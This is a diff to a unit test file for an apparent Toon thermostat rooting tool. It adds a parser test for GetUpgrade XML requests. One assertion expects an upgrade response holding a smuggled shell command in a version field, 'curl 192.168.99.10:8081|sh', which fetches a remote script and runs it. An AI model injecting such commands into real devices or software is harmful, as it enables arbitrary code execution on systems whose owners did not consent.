@@ -11,6 +11,7 @@ from toon_root.protocol import (
     make_token_body,
     make_upgrade_response,
     parse_boxtalk_xml,
+    parse_get_upgrade_details,
 )
 
 
@@ -60,8 +61,23 @@ class ProtocolTests(unittest.TestCase):
             self.assertEqual(root.attrib["destcommonname"], tricky_cn)
 
         upg_xml = make_upgrade_response("toon1", "55", "192.168.99.10", 8081)
-        self.assertIn("http://192.168.99.10:8081/payload.sh", upg_xml)
+        self.assertIn("7.;curl 192.168.99.10:8081|sh;;", upg_xml)
         self.assertIn("<DoUpgrade>true</DoUpgrade>", upg_xml)
+
+    def test_parse_get_upgrade_details_extracts_arch_ver_uuid_and_request_id(self):
+        xml = (
+            '<action class="invoke" uuid="qb-659916001600-1832A06REV:hcb_config" '
+            'serviceid="urn:hcb-hae-com:serviceId:specific1" commonname="qb-659916001600-1832A06REV">'
+            '<u:GetUpgrade xmlns:u="http://schema.homeautomationeurope.com/quby">'
+            "<Arch>nxt</Arch><Flav>uni</Flav><Ver>4.9.25</Ver><requestId>754-0</requestId>"
+            "</u:GetUpgrade></action>"
+        )
+        details = parse_get_upgrade_details(xml)
+        self.assertEqual(details["commonname"], "qb-659916001600-1832A06REV")
+        self.assertEqual(details["uuid"], "qb-659916001600-1832A06REV:hcb_config")
+        self.assertEqual(details["requestid"], "754-0")
+        self.assertEqual(details["arch"], "nxt")
+        self.assertEqual(details["ver"], "4.9.25")
 
 
 if __name__ == "__main__":
